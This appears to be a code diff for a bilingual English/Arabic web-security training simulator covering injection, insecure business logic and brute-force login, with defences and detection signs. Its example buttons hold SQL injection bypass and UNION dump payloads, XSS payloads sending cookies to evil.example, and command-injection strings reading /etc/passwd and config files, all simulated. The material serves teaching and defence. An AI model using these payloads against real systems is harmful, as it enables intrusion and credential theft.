+/* ---------------- A05 ---------------- */
+{id:'a05',code:'A05',name:'Injection',tag:'SQL injection, cross-site scripting and command injection, all live.',
+ lead:'When user input is glued straight into a query, a page or a shell command, the input stops being data and becomes code. Watch the query change as you type.',
+ how:['The app builds a command by <b>pasting your text</b> into it, like <code>WHERE user = \'</code> + input + <code>\'</code>.','A quote character <b>closes the string early</b>, and everything after it is read as part of the command.','You add your own logic, such as <b>OR 1=1</b>, a UNION, a script tag or a second shell command, and the server runs it.'],
+ goal:'Log in as admin without a password, dump the users table, steal a session with XSS, or run a system command.',
+ def:['<b>Use parameterised queries</b> (prepared statements) so input can never change the query.','Encode output for its context (HTML, JS, URL) and use a strict Content Security Policy.','Never pass user input to a shell; use safe APIs with argument arrays and allow-lists.','Validate input on the server, use least-privilege DB accounts, and add a WAF as a backup layer.'],
+ soc:['WAF or web logs containing <b>\' OR, UNION SELECT, --, &lt;script&gt;, ;cat</b> and encoded variants.','Database errors (syntax errors) appearing in application logs.','Web server processes spawning <b>sh, bash, cmd or powershell</b>.','Responses much larger than normal from search or login endpoints.'],
+ ar:{name:'الحقن',tag:'حقن SQL، والبرمجة النصية عبر المواقع (XSS)، وحقن الأوامر، وكلها حيّة.',
+ lead:'عندما تُلصق مدخلات المستخدم مباشرة في استعلام أو صفحة أو أمر نظام، تتوقف المدخلات عن كونها بيانات وتصبح شيفرة. راقب الاستعلام يتغيّر أثناء الكتابة.',
+ how:['يبني التطبيق الأمر عبر <b>لصق نصّك</b> فيه، مثل <span dir="ltr"><code>WHERE user = \'</code> + input + <code>\'</code></span>.','علامة الاقتباس <b>تُغلق النص مبكراً</b>، وكل ما بعدها يُقرأ كجزء من الأمر.','تضيف منطقك الخاص، مثل <b>OR 1=1</b> أو UNION أو وسم script أو أمر نظام ثانٍ، فينفّذه الخادم.'],
+ goal:'سجّل الدخول كمسؤول بلا كلمة مرور، أو استخرج جدول المستخدمين، أو اسرق جلسة عبر XSS، أو نفّذ أمراً على النظام.',
+ def:['<b>استخدم الاستعلامات ذات المعاملات</b> (prepared statements) حتى لا تستطيع المدخلات تغيير الاستعلام أبداً.','رمّز المخرجات حسب سياقها (HTML و JS و URL) واستخدم سياسة أمان محتوى (CSP) صارمة.','لا تمرّر مدخلات المستخدم إلى الصدفة (shell) أبداً؛ استخدم واجهات آمنة بمصفوفات معاملات وقوائم سماح.','تحقّق من المدخلات على الخادم، واستخدم حسابات قواعد بيانات بأقل الصلاحيات، وأضف جدار حماية تطبيقات الويب (WAF) كطبقة احتياطية.'],
+ soc:['سجلات WAF أو الويب التي تحتوي على <b dir="ltr">\' OR, UNION SELECT, --, &lt;script&gt;, ;cat</b> ونسخها المرمّزة.','أخطاء قاعدة البيانات (أخطاء صياغة) تظهر في سجلات التطبيق.','عمليات خادم الويب التي تُشغّل <b>sh أو bash أو cmd أو powershell</b>.','استجابات أكبر بكثير من المعتاد من نقاط البحث أو تسجيل الدخول.']},
+ build(el){
+  el.innerHTML=`<div class="tabs"><button class="on" data-tab="l">${tr('SQLi: login bypass','حقن SQL: تجاوز تسجيل الدخول')}</button><button data-tab="u">${tr('SQLi: UNION dump','حقن SQL: استخراج عبر UNION')}</button><button data-tab="x">${tr('Cross-site scripting','البرمجة النصية عبر المواقع (XSS)')}</button><button data-tab="c">${tr('Command injection','حقن الأوامر')}</button></div>
+  <div id="tl">
+   <div class="two"><div><label class="lbl" for="lu" style="margin-top:0">${tr('Username','اسم المستخدم')}</label><input class="fld" id="lu" value="admin" autocomplete="off" spellcheck="false" style="width:100%"></div><div><label class="lbl" for="lp" style="margin-top:0">${tr('Password','كلمة المرور')}</label><input class="fld" id="lp" value="" autocomplete="off" spellcheck="false" style="width:100%"></div></div>
+   <span class="lbl">${tr('The query the server builds, live (your input in red)','الاستعلام الذي يبنيه الخادم مباشرةً (مدخلاتك باللون الأحمر)')}</span><div class="sql" id="lq"></div>
+   <div style="margin-top:10px"><button class="btn red" id="lgo">${tr('Log in','تسجيل الدخول')}</button></div>
+   ${tries(["admin'--","' OR '1'='1' --","' OR 1=1 #","admin' AND 1=2 --","'"])}
+   <div id="lr"></div></div>
+  <div id="tu" hidden>
+   <label class="lbl" for="us" style="margin-top:0">${tr('Search products','البحث عن المنتجات')}</label><input class="fld" id="us" value="star" autocomplete="off" spellcheck="false" style="width:100%">
+   <span class="lbl">${tr('Live query','الاستعلام المباشر')}</span><div class="sql" id="uq"></div>
+   <div style="margin-top:10px"><button class="btn red" id="ugo">${tr('Search','بحث')}</button></div>
+   <div class="tries" style="margin-top:8px"><span>${tr('Work through it in order:','اتبع الخطوات بالترتيب:')}</span>
+    <button type="button" data-u="0">' ORDER BY 3 --</button><button type="button" data-u="1">' UNION SELECT 1,2 --</button><button type="button" data-u="2">' UNION SELECT table_name, 1 FROM information_schema.tables --</button><button type="button" data-u="3">' UNION SELECT username, password FROM users --</button></div>
+   <div id="ur"></div></div>
+  <div id="tx" hidden>
+   <p style="margin-top:0">${tr('A guestbook shows every comment to all visitors. It inserts your text into the page without encoding it.','دفتر زوّار يعرض كل تعليق لجميع الزوار، ويُدرج نصّك في الصفحة دون ترميز.')}</p>
+   <textarea class="fld" id="xc" rows="3" style="width:100%">${tr('Great telescope, five stars!','تلسكوب رائع، خمس نجوم!')}</textarea>
+   <div style="margin-top:10px"><button class="btn red" id="xgo">${tr('Post comment','نشر التعليق')}</button></div>
+   ${tries(['<script>fetch("//evil.example/?c="+document.cookie)<\/script>','<img src=x onerror=alert(document.cookie)>','<svg onload=location="//evil.example">'])}
+   <div class="brw" style="margin-top:12px"><div class="bar"><i></i><input value="https://shop.example/guestbook ${tr('(viewed by another customer)','(يشاهدها عميل آخر)')}" readonly aria-label="${tr('Address bar','شريط العنوان')}"></div><div class="pg" id="xb"><p><b>Maya:</b> ${tr('Arrived fast, love it.','وصل بسرعة، أحببته.')}</p></div></div>
+   <p class="note" style="margin-top:8px">${tr('Your code is never executed here. The simulator detects the payload and shows what a real browser would do.','لا تُنفَّذ شيفرتك هنا أبداً. يكتشف المحاكي الحمولة ويعرض ما كان سيفعله متصفح حقيقي.')}</p></div>
+  <div id="tc" hidden>
+   <p style="margin-top:0">${tr('A network tool pings any host you type. On the server it runs <code>ping -c 1 &lt;your input&gt;</code> in a shell.','أداة شبكة تنفّذ ping لأي مضيف تكتبه. على الخادم تُشغّل الأمر <code>ping -c 1 &lt;your input&gt;</code> داخل الصدفة (shell).')}</p>
+   <div class="cmd" style="margin-top:0"><input id="ch" value="8.8.8.8" aria-label="${tr('Host to ping','المضيف المراد فحصه')}" spellcheck="false" autocomplete="off"><button class="btn red" id="cgo">Ping</button></div>
+   ${tries(['8.8.8.8; whoami','8.8.8.8 && cat /etc/passwd','127.0.0.1 | ls -la','8.8.8.8; cat config.php'])}
+   <span class="lbl">${tr('Server shell','صدفة الخادم')}</span><div class="term" id="ct"></div></div>`;
+  const tabs={l:'tl',u:'tu',x:'tx',c:'tc'};
+  el.querySelectorAll('.tabs button').forEach(b=>b.onclick=()=>{el.querySelectorAll('.tabs button').forEach(x=>x.classList.toggle('on',x===b));for(const k in tabs)$(tabs[k]).hidden=k!==b.dataset.tab});
+
+  /* --- tiny SQL engine --- */
+  const USERS=[{id:1,username:'admin',password:'Xk9#vQ2!mP',email:'admin@orbit.example',role:'admin'},{id:2,username:'bob',password:'hunter2',email:'bob@orbit.example',role:'user'},{id:3,username:'carol',password:'C4rol!2026',email:'carol@orbit.example',role:'user'}];
+  const PRODUCTS=[{name:'Star map poster',price:'19.00'},{name:'Starlight telescope',price:'499.00'},{name:'Moon lamp',price:'35.00'},{name:'Astronaut ice cream',price:'6.50'}];
+  const cutComment=q=>{let s=false;for(let i=0;i<q.length;i++){const ch=q[i];if(ch==="'")s=!s;else if(!s&&(q.startsWith('--',i)||ch==='#'))return i;}return q.length};
+  const quotesOdd=q=>((q.match(/'/g)||[]).length%2)===1;
+  const hl=(pre,inp,post,q)=>{const full=pre+inp+post,cut=cutComment(full);let h='';
+   const seg=(a,b,cls)=>{const s=full.slice(a,b);return s?`<span class="${cls}">${esc(s)}</span>`:''};
+   const kw=s=>esc(s).replace(/\b(SELECT|FROM|WHERE|AND|OR|UNION|LIKE|ORDER BY)\b/g,'<span class="k">$1</span>');
+   const parts=[[0,pre.length,''],[pre.length,pre.length+inp.length,'u'],[pre.length+inp.length,full.length,'']];
+   for(const[a,b,c] of parts){const e=Math.min(b,cut);if(a<e)h+=c?seg(a,e,'u'):kw(full.slice(a,e));if(b>cut){const s=Math.max(a,cut);h+=seg(s,b,'c')}}
+   return h};
+  function tok(s){const T=[];const re=/\s*(?:'([^']*)'|(\d+)|([A-Za-z_][\w.]*)|(<>|!=|=)|([();]))/y;let m;re.lastIndex=0;
+   while(re.lastIndex<s.length){const at=re.lastIndex;m=re.exec(s);if(!m){if(/^\s*$/.test(s.slice(at)))break;throw Error("syntax error near '"+s.slice(at,at+12)+"'")}
+    if(m[1]!==undefined)T.push({t:'s',v:m[1]});else if(m[2])T.push({t:'n',v:+m[2]});else if(m[3])T.push({t:'w',v:m[3].toLowerCase()});else if(m[4])T.push({t:'o',v:m[4]});else T.push({t:'p',v:m[5]})}
+   return T}
+  function evalWhere(T,row){let i=0;const pk=()=>T[i],nx=()=>T[i++];
+   const operand=()=>{const t=nx();if(!t)throw Error('unexpected end of query');if(t.t==='s'||t.t==='n')return t.v;if(t.t==='w'){if(t.v==='true')return 1;if(t.v==='false')return 0;if(t.v in row)return row[t.v];throw Error("Unknown column '"+t.v+"' in 'where clause'")}throw Error("syntax error near '"+t.v+"'")};
+   const factor=()=>{const t=pk();if(t&&t.t==='p'&&t.v==='('){nx();const v=expr();if(!pk()||pk().v!==')')throw Error('missing )');nx();return v}
+    if(t&&t.t==='w'&&t.v==='not'){nx();return !factor()}
+    const a=operand(),o=pk();if(o&&o.t==='o'){nx();const b=operand();const eq=String(a)===String(b);return o.v==='='?eq:!eq}return !!(+a||a&&isNaN(a))};
+   const term=()=>{let v=factor();while(pk()&&pk().t==='w'&&pk().v==='and'){nx();const r=factor();v=v&&r}return v};
+   const expr=()=>{let v=term();while(pk()&&pk().t==='w'&&pk().v==='or'){nx();const r=term();v=v||r}return v};
+   const v=expr();const rest=T.slice(i);return {v,rest}}
+
+  const lq=()=>{const u=$('lu').value,p=$('lp').value;$('lq').innerHTML=hl("SELECT * FROM users WHERE username = '",u,"' AND password = '"+p+"'")};
+  const login=()=>{const u=$('lu').value,p=$('lp').value;const q=`SELECT * FROM users WHERE username = '${u}' AND password = '${p}'`;
+   const eff=q.slice(0,cutComment(q));const R=$('lr');
+   try{if(quotesOdd(eff))throw Error("You have an error in your SQL syntax; check the manual near '"+u.slice(-12)+"'");
+    const where=eff.slice(eff.indexOf('WHERE')+5);const T=tok(where);let stack='';
+    let semi=T.findIndex(t=>t.t==='p'&&t.v===';');let TT=semi>=0?T.slice(0,semi):T;if(semi>=0)stack=where.slice(where.indexOf(';')+1).trim();
+    const rows=USERS.filter(r=>{const {v,rest}=evalWhere(TT,r);if(rest.length)throw Error("syntax error near '"+rest.map(x=>x.v).join(' ')+"'");return v});
+    if(!rows.length){R.innerHTML=`<div class="res">${tr('0 rows returned. <b>Login failed.</b>','أُعيد 0 صفوف. <b>فشل تسجيل الدخول.</b>')} ${u.includes("'")?tr('The query ran, but your condition matched nobody. Make it always true, or comment out the password check.','نُفّذ الاستعلام، لكن شرطك لم يطابق أحداً. اجعله صحيحاً دائماً، أو عطّل فحص كلمة المرور بتعليق (comment).'):tr('Try breaking out of the string with a quote.','جرّب الخروج من النص بعلامة اقتباس.')}</div>`;return}
+    const legit=rows.length===1&&rows[0].username===u&&rows[0].password===p;
+    R.innerHTML=`<div class="res ${legit?'good':'bad'}">${tr(`${rows.length} row(s) returned. <b>Logged in as ${esc(rows[0].username)}</b> (role: ${esc(rows[0].role)}).`,`عدد الصفوف المُعادة: ${rows.length}. <b>تم الدخول باسم ${esc(rows[0].username)}</b> (الدور: ${esc(rows[0].role)}).`)}<table><tr><th>id</th><th>username</th><th>role</th></tr>${rows.map(r=>`<tr><td>${r.id}</td><td>${r.username}</td><td>${r.role}</td></tr>`).join('')}</table></div>`;
+    if(!legit)breach(tr(`You logged in as "${rows[0].username}" without knowing the password. The quote broke out of the string and your SQL rewrote the WHERE clause.`,`دخلت باسم «${rows[0].username}» دون معرفة كلمة المرور. كسرت علامة الاقتباس النص، وأعادت شيفرة SQL الخاصة بك كتابة شرط WHERE.`),eff.trim()+'\n\u2192 '+rows.length+' row(s); first row = '+rows[0].username);
+   }catch(e){R.innerHTML=`<div class="res bad"><b>500 Internal Server Error</b><br><code>${esc(e.message)}</code><br><span class="note">${tr('A raw database error leaking to the user is itself a clue: it proves the input reaches the SQL.','ظهور خطأ قاعدة بيانات خام للمستخدم هو بحد ذاته دليل: يثبت أن المدخلات تصل إلى استعلام SQL.')}</span></div>`}};
+  ['lu','lp'].forEach(i=>{$(i).oninput=lq;$(i).onkeydown=e=>{if(e.key==='Enter')login()}});$('lgo').onclick=login;lq();
+  bindTries($('tl'),["admin'--","' OR '1'='1' --","' OR 1=1 #","admin' AND 1=2 --","'"],t=>{$('lu').value=t;$('lp').value='anything';lq();login()});
+
+  const uq=()=>{$('uq').innerHTML=hl("SELECT name, price FROM products WHERE name LIKE '%",$('us').value,"%'")};
+  const TABLES={users:USERS,products:PRODUCTS,'information_schema.tables':[{table_name:'users'},{table_name:'products'},{table_name:'orders'}],'information_schema.columns':['id','username','password','email','role'].map(c=>({column_name:c,table_name:'users'}))};
+  const usearch=()=>{const s=$('us').value;const q=`SELECT name, price FROM products WHERE name LIKE '%${s}%'`;const eff=q.slice(0,cutComment(q)).trim();const R=$('ur');
+   try{if(quotesOdd(eff))throw Error("You have an error in your SQL syntax near '"+s.slice(-14)+"'");
+    const base=s.split("'")[0].toLowerCase();let rows=PRODUCTS.filter(p=>p.name.toLowerCase().includes(base)).map(p=>[p.name,p.price]);
+    const ob=eff.match(/order\s+by\s+(\d+)\s*$/i);
+    if(ob){if(+ob[1]>2)throw Error("Unknown column '"+ob[1]+"' in 'order clause'");R.innerHTML=`<div class="res">${tr(`ORDER BY ${ob[1]} worked, so the query has at least ${ob[1]} column(s). Try 3 to find the limit.`,`نجح ORDER BY ${ob[1]}، إذن يحتوي الاستعلام على ${ob[1]} عمود على الأقل. جرّب 3 لمعرفة الحد.`)}</div>`;return}
+    const um=eff.match(/union\s+(?:all\s+)?select\s+(.+?)(?:\s+from\s+([\w.]+))?\s*$/i);let dumped=null;
+    if(/union/i.test(eff)&&!um)throw Error('syntax error in UNION clause');
+    if(um){const cols=um[1].split(',').map(c=>c.trim());if(cols.length!==2)throw Error('The used SELECT statements have a different number of columns ('+cols.length+' vs 2)');
+     const tn=(um[2]||'').toLowerCase();const src=tn?TABLES[tn]:[{}];if(!src)throw Error("Table '"+tn+"' doesn't exist");
+     const val=(c,r)=>{const cl=c.toLowerCase();if(/^\d+$/.test(c))return c;if(/^'.*'$/.test(c))return c.slice(1,-1);if(cl==='null')return 'NULL';if(cl==='@@version'||cl==='version()')return '8.0.36-MySQL';if(cl==='database()')return 'orbit_shop';if(cl==='user()')return 'web@localhost';if(cl in r)return r[cl];throw Error("Unknown column '"+c+"' in 'field list'")};
+     const extra=src.map(r=>cols.map(c=>val(c,r)));rows=rows.concat(extra.map(x=>[x[0],x[1],1]));
+     if(tn==='users'||tn.startsWith('information_schema'))dumped=tn}
+    R.innerHTML=`<div class="res ${dumped?'bad':''}"><b>${tr(rows.length+' result(s)','عدد النتائج: '+rows.length)}</b><table><tr><th>name</th><th>price</th></tr>${rows.map(r=>`<tr${r[2]?' style="color:#ffb4a6"':''}><td>${esc(r[0])}</td><td>${esc(r[1])}</td></tr>`).join('')}</table>${um&&!dumped?`<p class="note" style="margin:8px 0 0">${tr('The UNION works. Now pull data from another table.','نجح UNION. الآن اسحب بيانات من جدول آخر.')}</p>`:''}</div>`;
+    if(dumped==='users')breach(tr('You dumped every username and password from the users table through a product search box.','استخرجت كل أسماء المستخدمين وكلمات المرور من جدول users عبر مربع البحث عن المنتجات.'),"UNION SELECT username, password FROM users\n\u2192 admin : Xk9#vQ2!mP\n\u2192 bob   : hunter2\n\u2192 carol : C4rol!2026");
+    else if(dumped)R.innerHTML+='<div class="res">'+tr('You mapped the database. Now select username and password from users.','رسمت خريطة قاعدة البيانات. الآن اختر username و password من جدول users.')+'</div>';
+   }catch(e){R.innerHTML=`<div class="res bad"><b>${tr('Database error','خطأ في قاعدة البيانات')}</b><br><code>${esc(e.message)}</code></div>`}};
+  $('us').oninput=uq;$('us').onkeydown=e=>{if(e.key==='Enter')usearch()};$('ugo').onclick=usearch;uq();
+  const UP=["' ORDER BY 3 --","' UNION SELECT 1,2 --","' UNION SELECT table_name, 1 FROM information_schema.tables --","' UNION SELECT username, password FROM users --"];
+  $('tu').querySelectorAll('[data-u]').forEach(b=>b.onclick=()=>{$('us').value=UP[+b.dataset.u];uq();usearch()});
+
+  const xpost=()=>{const v=$('xc').value;const bad=/<\s*script|\bon\w+\s*=|javascript:|<\s*iframe|<\s*svg|<\s*img[^>]*src/i.test(v);
+   $('xb').insertAdjacentHTML('beforeend',`<p><b>${tr('You:','أنت:')}</b> ${bad?`<code style="background:#ffe1da;color:#8a1a06;padding:2px 4px;border-radius:4px">${esc(v)}</code>`:esc(v)}</p>`);
+   if(bad){$('xb').insertAdjacentHTML('beforeend',`<div class="leak">\u26a0 ${tr('Browser of every visitor runs your code:','متصفح كل زائر ينفّذ شيفرتك:')}\nGET https://evil.example/?c=session=7f3a9c21e0b4; role=customer; cart=88123\n\u2192 ${tr('attacker now replays this cookie and is logged in as the victim.','يعيد المهاجم الآن استخدام ملف تعريف الارتباط هذا ويصبح مسجّل الدخول باسم الضحية.')}</div>`);
+    breach(tr('Your comment was stored and runs as JavaScript in every visitor\u2019s browser. Their session cookie is sent to the attacker.','خُزّن تعليقك ويعمل كشيفرة JavaScript في متصفح كل زائر، ويُرسَل ملف تعريف ارتباط الجلسة الخاص بهم إلى المهاجم.'),'Stored XSS in /guestbook\nPayload: '+v.slice(0,90)+'\nStolen: session=7f3a9c21e0b4')}};
+  $('xgo').onclick=xpost;bindTries($('tx'),['<script>fetch("//evil.example/?c="+document.cookie)<\/script>','<img src=x onerror=alert(document.cookie)>','<svg onload=location="//evil.example">'],t=>{$('xc').value=t;xpost()});
+
+  const OUT={whoami:'www-data',id:'uid=33(www-data) gid=33(www-data) groups=33(www-data)','cat /etc/passwd':'root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\ndeploy:x:1000:1000:Deploy user:/home/deploy:/bin/bash','ls':'config.php  index.php  ping.php  uploads','ls -la':'drwxr-xr-x  www-data  .\n-rw-r--r--  www-data  config.php\n-rw-r--r--  www-data  index.php\n-rw-r--r--  www-data  ping.php\ndrwxrwxrwx  www-data  uploads','uname -a':'Linux web-01 6.8.0-49-generic x86_64 GNU/Linux','pwd':'/var/www/html','hostname':'web-01','cat config.php':"<?php\n$db_user = 'root';\n$db_pass = 'Sup3rS3cret!';\n$api_key = 'live_9f2c\u2026';"};
+  const cping=()=>{const v=$('ch').value;const t=$('ct');t.innerHTML+=`<span class="p">www-data@web-01$</span> ping -c 1 <span style="color:#ffb4a6">${esc(v)}</span>\n`;
+   const parts=v.split(/\s*(?:;|&&|\|\||\||\n|`|\$\()\s*/).filter(Boolean);const host=parts[0]||'';
+   t.innerHTML+=/^[\w.-]+$/.test(host)?`PING ${esc(host)}: 56 data bytes\n64 bytes from ${esc(host)}: icmp_seq=0 ttl=117 time=12.4 ms\n`:`<span class="e">ping: unknown host</span>\n`;
+   const inj=parts.slice(1).map(c=>c.replace(/[`)]$/,'').trim());
+   for(const c of inj){t.innerHTML+=`<span class="e">${esc(OUT[c]??('sh: running "'+c+'"\u2026 done'))}</span>\n`}
+   t.scrollTop=1e6;
+   if(inj.length)breach(tr('Your second command ran on the web server with its permissions. From here an attacker can read secrets or open a reverse shell.','نُفّذ أمرك الثاني على خادم الويب بصلاحياته. من هنا يستطيع المهاجم قراءة الأسرار أو فتح صدفة عكسية (reverse shell).'),'sh -c "ping -c 1 '+v+'"\n\u2192 executed: '+inj.join(' , '))};
+  $('cgo').onclick=cping;$('ch').onkeydown=e=>{if(e.key==='Enter')cping()};bindTries($('tc'),['8.8.8.8; whoami','8.8.8.8 && cat /etc/passwd','127.0.0.1 | ls -la','8.8.8.8; cat config.php'],t=>{$('ch').value=t;cping()});
+ }},
+
+/* ---------------- A06 ---------------- */
+{id:'a06',code:'A06',name:'Insecure design',tag:'Buy a $400 camera for almost nothing by abusing the shop\u2019s logic.',
+ lead:'Nothing here is a coding bug. The checkout simply was never designed with abuse in mind: it trusts quantities, and a coupon can be used again and again.',
+ how:['The designers assumed customers would only enter <b>positive quantities</b> and use <b>one coupon</b>.','No one wrote those rules down as requirements, so no one built or tested them.','An attacker types <b>-1</b> or clicks Apply ten times and the maths works in their favour.'],
+ goal:'Check out with a total lower than the real price, or make the shop pay you.',
+ def:['<b>Threat model</b> features at design time: ask \u201chow could this be abused?\u201d','Write abuse cases as requirements and tests: limits, one-time coupons, sane ranges.','Recalculate prices and discounts on the server; never trust client totals.','Rate-limit and monitor high-value business flows (refunds, gift cards, transfers).'],
+ soc:['Orders with <b>negative or zero totals</b>, or quantities outside normal ranges.','The same coupon applied <b>many times</b> to one order or account.','Refund volume per customer far above baseline.','Fraud team reports: business logic abuse rarely trips classic security alerts.'],
+ ar:{name:'التصميم غير الآمن',tag:'اشترِ كاميرا بـ 400 دولار مقابل لا شيء تقريباً عبر استغلال منطق المتجر.',
+ lead:'لا يوجد هنا أي خطأ برمجي. ببساطة لم تُصمَّم عملية الدفع مع التفكير في إساءة الاستخدام: فهي تثق بالكميات، ويمكن استخدام القسيمة مرة بعد مرة.',
+ how:['افترض المصممون أن العملاء سيُدخلون <b>كميات موجبة</b> فقط ويستخدمون <b>قسيمة واحدة</b>.','لم يكتب أحد هذه القواعد كمتطلبات، فلم يبنها أحد ولم يختبرها.','يكتب المهاجم <b>-1</b> أو ينقر «تطبيق» عشر مرات، فتعمل الحسابات لصالحه.'],
+ goal:'أتمم الشراء بإجمالي أقل من السعر الحقيقي، أو اجعل المتجر يدفع لك.',
+ def:['<b>نمذجة التهديدات</b> للميزات أثناء التصميم: اسأل «كيف يمكن إساءة استخدام هذا؟»','اكتب حالات إساءة الاستخدام كمتطلبات واختبارات: حدود، وقسائم لمرة واحدة، ونطاقات منطقية.','أعد حساب الأسعار والخصومات على الخادم، ولا تثق أبداً بالإجماليات القادمة من العميل.','حدّد معدل الطلبات وراقب العمليات التجارية عالية القيمة (الاسترداد، بطاقات الهدايا، التحويلات).'],
+ soc:['طلبات <b>بإجمالي سالب أو صفري</b>، أو كميات خارج النطاق الطبيعي.','القسيمة نفسها مطبّقة <b>مرات عديدة</b> على طلب أو حساب واحد.','حجم استرداد لكل عميل أعلى بكثير من خط الأساس.','بلاغات فريق مكافحة الاحتيال: إساءة استخدام منطق الأعمال نادراً ما تُطلق التنبيهات الأمنية التقليدية.']},
+ build(el){
+  const A6T=[tr('Apply coupon 4 times','تطبيق القسيمة 4 مرات'),tr('Set quantity to -1','ضبط الكمية على -1')];
+  el.innerHTML=`<div class="brw"><div class="bar"><i></i><input value="https://shop.example/cart" readonly aria-label="${tr('Address bar','شريط العنوان')}"></div><div class="pg">
+   <div class="shopitem"><div class="pic" aria-hidden="true"></div><div style="flex:1 1 180px"><b>${tr('Orbital camera, 4K','كاميرا مدارية 4K')}</b><br>${tr('$400.00 each','$400.00 للقطعة')}</div><label>${tr('Qty','الكمية')} <input id="q6" type="number" value="1" style="width:90px;display:inline-block"></label></div>
+   <div style="display:flex;gap:8px;margin-top:12px;flex-wrap:wrap"><input id="cp6" value="WELCOME100" aria-label="${tr('Coupon code','رمز القسيمة')}" style="flex:1 1 160px;width:auto"><button class="btn sm blue" id="ap6">${tr('Apply coupon','تطبيق القسيمة')}</button></div>
+   <table style="margin-top:12px"><tr><td>${tr('Subtotal','المجموع الفرعي')}</td><td id="st6"></td></tr><tr><td>${tr('Coupons applied','القسائم المطبّقة')}</td><td id="cc6"></td></tr><tr><th>${tr('Total','الإجمالي')}</th><th id="tt6"></th></tr><tr><td>${tr('Your wallet','محفظتك')}</td><td>$60.00</td></tr></table>
+   <div style="margin-top:12px"><button class="btn red" id="co6">${tr('Checkout','إتمام الشراء')}</button></div><div id="r6" style="margin-top:10px"></div></div></div>
+   ${tries(A6T)}`;
+  let coupons=0;const calc=()=>{const q=parseInt($('q6').value||'0',10);const sub=q*400,tot=sub-coupons*100;$('st6').textContent='$'+sub.toFixed(2);$('cc6').textContent=coupons+' \u00d7 $100';$('tt6').textContent=(tot<0?'-$':'$')+Math.abs(tot).toFixed(2);return{q,tot}};
+  $('q6').oninput=calc;$('ap6').onclick=()=>{if($('cp6').value.trim().toUpperCase()==='WELCOME100'){coupons++;calc();$('r6').innerHTML=`<p style="color:#0b7a4b">${tr('Coupon applied!','تم تطبيق القسيمة!')} (${coupons}\u00d7)</p>`}else $('r6').textContent=tr('Unknown coupon.','قسيمة غير معروفة.')};
+  $('co6').onclick=()=>{const{q,tot}=calc();
+   if(q<=0&&tot<0){$('r6').innerHTML=`<div class="leak">${tr(`Order #55120 confirmed. Refund of $${(-tot).toFixed(2)} sent to your wallet.`,`تم تأكيد الطلب #55120. أُرسل مبلغ استرداد قدره $${(-tot).toFixed(2)} إلى محفظتك.`)}</div>`;return breach(tr(`The shop just paid you $${(-tot).toFixed(2)}. A negative quantity turned the purchase into a refund.`,`دفع لك المتجر للتو $${(-tot).toFixed(2)}. حوّلت الكمية السالبة عملية الشراء إلى استرداد.`),`qty=${q}  \u2192 subtotal $${q*400}\nNo server rule: quantity must be \u2265 1`)}
+   if(q>=1&&tot<q*400&&tot<=60){$('r6').innerHTML=`<div class="leak">${tr(`Order #55121 confirmed. ${q} camera(s) shipped for $${Math.max(tot,0).toFixed(2)}.`,`تم تأكيد الطلب #55121. شُحن عدد ${q} من الكاميرات مقابل $${Math.max(tot,0).toFixed(2)}.`)}</div>`;return breach(tr(`You bought $${q*400} of cameras for $${Math.max(tot,0).toFixed(2)} by stacking the same coupon ${coupons} times.`,`اشتريت كاميرات بقيمة $${q*400} مقابل $${Math.max(tot,0).toFixed(2)} فقط عبر تكرار القسيمة نفسها ${coupons} مرات.`),`coupon WELCOME100 applied ${coupons}\u00d7\nNo rule: one coupon per order`)}
+   if(tot>60)$('r6').innerHTML='<p style="color:#b3261e">'+tr('Insufficient funds. You have $60.00. Can you change the maths?','الرصيد غير كافٍ. لديك $60.00. هل يمكنك تغيير الحسابات؟')+'</p>';else $('r6').textContent=tr('Nothing to buy.','لا يوجد ما تشتريه.')};
+  bindTries(el,A6T,t=>{if(t===A6T[0]){for(let i=0;i<4;i++)$('ap6').click()}else{$('q6').value=-1;coupons=0}calc();$('co6').click()});
+  calc();
+ }},
+
+/* ---------------- A07 ---------------- */
+{id:'a07',code:'A07',name:'Authentication failures',tag:'Brute-force an admin login that has no rate limit and no MFA.',
+ lead:'If a login lets you guess forever, a list of common passwords will get in eventually. Turn the defences on to see the same attack fail.',
+ how:['The attacker knows a valid username, <b>j.smith</b>, from a staff page or a past leak.','They feed a <b>wordlist</b> of common and leaked passwords to the login form, thousands per minute.','There is <b>no lockout, no rate limit and no MFA</b>, so the right password just works.'],
+ goal:'Launch the attack with defences off and get into j.smith\u2019s account.',
+ def:['<b>Require MFA</b>, ideally phishing-resistant (passkeys, FIDO2).','Rate-limit and progressively delay failed logins per account and per IP.','Block known-breached and common passwords at sign-up and reset.','Use generic error messages and protect session IDs (rotate on login, secure cookies).'],
+ soc:['Many <b>failed logins</b> for one account, or one password tried across many accounts (spraying).','A <b>success right after a run of failures</b>, especially from a new IP or country.','Logins from known VPN, TOR or hosting provider ranges.','MFA fatigue: repeated push prompts denied, then one approved.'],
+ ar:{name:'إخفاقات المصادقة',tag:'نفّذ هجوم القوة الغاشمة على دخول مسؤول بلا حدّ لعدد المحاولات وبلا مصادقة متعددة العوامل.',
+ lead:'إذا سمحت صفحة الدخول بالتخمين إلى ما لا نهاية، فستنجح قائمة كلمات المرور الشائعة في الدخول عاجلاً أم آجلاً. فعّل الدفاعات لترى الهجوم نفسه يفشل.',
+ how:['يعرف المهاجم اسم مستخدم صالحاً، <b>j.smith</b>، من صفحة الموظفين أو من تسريب سابق.','يغذّي نموذج الدخول <b>بقائمة كلمات</b> من كلمات المرور الشائعة والمسرّبة، آلاف المحاولات في الدقيقة.','لا يوجد <b>قفل للحساب ولا حدّ للمعدل ولا مصادقة متعددة العوامل (MFA)</b>، فتنجح كلمة المرور الصحيحة ببساطة.'],
+ goal:'أطلق الهجوم والدفاعات معطّلة، وادخل إلى حساب j.smith.',
+ def:['<b>اشترط المصادقة متعددة العوامل</b>، ويُفضَّل أن تكون مقاومة للتصيّد (مفاتيح المرور passkeys و FIDO2).','حدّد معدل محاولات الدخول الفاشلة وأبطئها تدريجياً لكل حساب ولكل عنوان IP.','امنع كلمات المرور الشائعة والمعروف تسريبها عند التسجيل وإعادة التعيين.','استخدم رسائل خطأ عامة، واحمِ معرّفات الجلسات (جدّدها عند الدخول، واستخدم ملفات تعريف ارتباط آمنة).'],
